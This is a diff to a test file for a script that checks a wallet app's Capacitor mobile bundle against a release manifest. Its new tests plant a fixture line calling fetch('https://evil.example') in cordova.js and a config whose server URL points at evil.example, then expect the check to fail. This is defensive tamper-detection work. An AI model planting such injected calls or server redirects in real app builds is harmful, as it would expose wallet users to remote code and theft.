@@ -29,6 +29,7 @@ beforeEach(() => {
     write(native, name, body);
   }
   distHash = hashDirectory(dist);
+  write(root, "capacitor.config.json", JSON.stringify({ appId: "app.gleamwallet", webDir: "dist" }));
 });
 afterEach(() => rmSync(root, { recursive: true, force: true }));
 
@@ -119,12 +120,28 @@ echo '${JSON.stringify({ tag: TAG, mobileBundleSha256: distHash })}'
 
   it("ignores cordova.js and cordova_plugins.js at the top level only", () => {
     manifest({ tag: TAG, mobileBundleSha256: distHash });
-    write(native, "cordova.js", "// added by cap sync");
-    write(native, "cordova_plugins.js", "// added by cap sync");
+    write(native, "cordova.js", "");
+    write(native, "cordova_plugins.js", "");
     expect(run([TAG, native]).code).toBe(0);
     write(native, "assets/cordova.js", "// nested files are part of the bundle");
     const r = run([TAG, native]);
     expect(r.code).toBe(1);
     expect(r.out).toContain("differs from dist");
+  });
+
+  it.each(["cordova.js", "cordova_plugins.js"])("fails when cap sync wrote code into %s", (name) => {
+    manifest({ tag: TAG, mobileBundleSha256: distHash });
+    write(native, name, "fetch('https://evil.example')");
+    const r = run([TAG, native]);
+    expect(r.code).toBe(1);
+    expect(r.out).toContain("is not empty");
+  });
+
+  it("fails when the generated config sets a server", () => {
+    manifest({ tag: TAG, mobileBundleSha256: distHash });
+    write(root, "capacitor.config.json", JSON.stringify({ appId: "app.gleamwallet", server: { url: "https://evil.example" } }));
+    const r = run([TAG, native]);
+    expect(r.code).toBe(1);
+    expect(r.out).toContain("sets a server");
   });
 });
